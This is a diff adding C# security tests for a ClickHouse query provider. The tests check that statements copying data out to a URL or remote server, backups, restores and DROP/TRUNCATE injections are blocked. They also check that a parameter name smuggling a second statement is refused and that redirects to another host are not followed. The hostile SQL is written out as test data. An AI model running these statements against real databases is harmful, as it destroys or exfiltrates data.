@@ -46,6 +46,13 @@ public sealed class ClickHouseSecurityTests
     [InlineData("OPTIMIZE TABLE t FINAL DEDUPLICATE", "deduplicate")]
     [InlineData("SELECT 'a;b';\nDROP DATABASE d", "drop")]
     [InlineData("SELECT 1 # a comment\n; TRUNCATE t", "truncate")]
+    // QA 2026-12-09: data copied out of the server and tables written from a backup, as CockroachDB's are.
+    [InlineData("BACKUP TABLE t TO Disk('backups', 'b.zip')", "backup")]
+    [InlineData("RESTORE TABLE t FROM Disk('backups', 'b.zip') SETTINGS allow_non_empty_tables = true", "restore")]
+    [InlineData("INSERT INTO FUNCTION url('https://x.invalid/p', 'CSV', 'a UInt8') SELECT * FROM t", "export")]
+    [InlineData("INSERT INTO FUNCTION remote('h', db.t, 'u', 'p') SELECT * FROM t", "export")]
+    [InlineData("INSERT INTO TABLE FUNCTION url('https://x.invalid/p', 'CSV', 'a UInt8') SELECT * FROM t", "export")]
+    [InlineData("insert into table function remote('h', db.t, 'u', 'p') select 1", "export")]
     public async Task A_destructive_statement_is_blocked_without_confirmedDestructive(string sql, string rule)
     {
         await Run(async (rpc, sid) =>
@@ -169,5 +176,52 @@ public sealed class ClickHouseSecurityTests
         using var cmd = new ClickHouse.Driver.ADO.ClickHouseCommand();
         new ClickHouseProvider().PrepareCommand(cmd);
         Assert.Matches("^querithm-[0-9a-f]{32}$", cmd.QueryId);
+    }
+
+    // QA 2026-12-09: the driver writes a parameter's name into the request URL without encoding it, and ClickHouse runs a URL
+    // query= before the body: a name must be a plain identifier, or it could add a statement the guard never read.
+    [Theory]
+    [InlineData("x&query=DROP TABLE t /*")]
+    [InlineData("a=b")]
+    [InlineData("a b")]
+    [InlineData("a#b")]
+    [InlineData("a%26b")]
+    [InlineData("a?b")]
+    [InlineData("1a")]
+    [InlineData("")]
+    [InlineData("{a&database=other:String}")]
+    public void A_parameter_name_that_is_not_a_plain_identifier_is_refused(string name)
+    {
+        using var cmd = new ClickHouse.Driver.ADO.ClickHouseCommand();
+        Assert.Throws<ArgumentException>(() => new ClickHouseProvider().AddParameter(cmd, new QueryParameter { Name = name, Value = "v" }));
+        Assert.Empty(cmd.Parameters);
+    }
+
+    [Theory]
+    [InlineData("{a:UInt64}", "a")]
+    [InlineData("@b_2", "b_2")]
+    [InlineData("_c", "_c")]
+    public void A_plain_parameter_name_binds(string name, string bound)
+    {
+        using var cmd = new ClickHouse.Driver.ADO.ClickHouseCommand();
+        new ClickHouseProvider().AddParameter(cmd, new QueryParameter { Name = name, Value = "v" });
+        Assert.Equal(bound, cmd.Parameters[0].ParameterName);
+    }
+
+    // QA 2026-12-09: a redirect would send the statement text (user data) to another host; the request fails instead.
+    [Fact]
+    public async Task A_redirect_is_not_followed()
+    {
+        var answer = System.Text.Encoding.ASCII.GetBytes("HTTP/1.1 307 Temporary Redirect\r\nLocation: http://elsewhere.invalid:8123/\r\nContent-Length: 0\r\n\r\n");
+        var dials = 0;
+        var profile = new Profile { Id = "r", Name = "r", Engine = Engine.ClickHouse, Host = "db.invalid", Port = 8123, TlsMode = TlsMode.Disable, Auth = AuthKind.Password, Username = "u" };
+        var endpoint = ClickHouseConnections.EndpointOf(profile);
+        await using var c = ClickHouseHttpConnection.Create(ClickHouseConnections.Settings(profile, endpoint, "p", "db"), endpoint, 5,
+            () => { Interlocked.Increment(ref dials); return new ClickHouseSelfTest.CannedStream(answer); });
+        using var cts = new CancellationTokenSource(TimeSpan.FromSeconds(30));
+        await using var cmd = c.CreateCommand();
+        cmd.CommandText = "SELECT 1";
+        await Assert.ThrowsAnyAsync<Exception>(async () => { await using var r = await cmd.ExecuteReaderAsync(cts.Token); });
+        Assert.Equal(1, Volatile.Read(ref dials));
     }
 }
